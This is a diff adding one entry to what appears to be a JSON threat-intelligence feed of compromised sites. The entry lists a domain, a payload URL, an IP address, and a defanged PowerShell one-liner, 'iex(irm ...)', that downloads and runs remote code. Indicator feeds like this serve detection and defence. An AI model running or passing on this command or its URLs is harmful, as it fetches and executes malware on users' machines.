@@ -1396,5 +1396,27 @@
     ],
     "ReportId": "cmxp6olul18450omllxe23ryb",
     "ScannedAt": "2026-12-15T20:58:27.142000+00:00"
+  },
+  {
+    "UrlDomain": "mut-haber.com.tr",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "104.21.64.3"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iex(irm nersdeoyioyrpr[.]com/h)",
+    "ResolvedDownloadUrl": [
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxpc4xbr00090oml3n5l5kpw",
+    "ScannedAt": "2026-12-15T23:31:06.581000+00:00"
   }
 ]
